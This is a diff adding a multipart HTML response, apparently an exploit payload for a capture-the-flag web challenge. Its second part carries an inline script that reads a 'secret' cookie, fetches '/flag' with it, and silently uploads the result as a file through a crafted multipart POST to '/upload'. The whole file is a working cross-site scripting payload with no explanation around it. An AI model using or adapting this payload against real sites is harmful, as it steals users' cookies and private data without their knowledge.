@@ -1,0 +1,9 @@
+--abc
+Content-Type: text/html; charset=utf-8
+
+<!doctype html><html><body>stage1</body></html>
+--abc
+Content-Type: text/html; charset=utf-8
+
+<!doctype html><html><body><script>(async()=>{try{const m=document.cookie.match(/(?:^|;\s*)secret=([0-9a-f]+)/);if(!m)return;const s=m[1];const flag=await (await fetch('/flag?secret='+encodeURIComponent(s))).text();const b='----x';const body=`--${b}\r\nContent-Disposition: form-data; name="file"; filename="flag.txt"\r\nContent-Type: text/plain\r\n\r\n${flag}\r\n--${b}--\r\n`;await fetch('/upload',{method:'POST',headers:{'Content-Type':'multipart/form-data; boundary='+b},body});}catch(e){}})();</script>stage2</body></html>
+--abc--
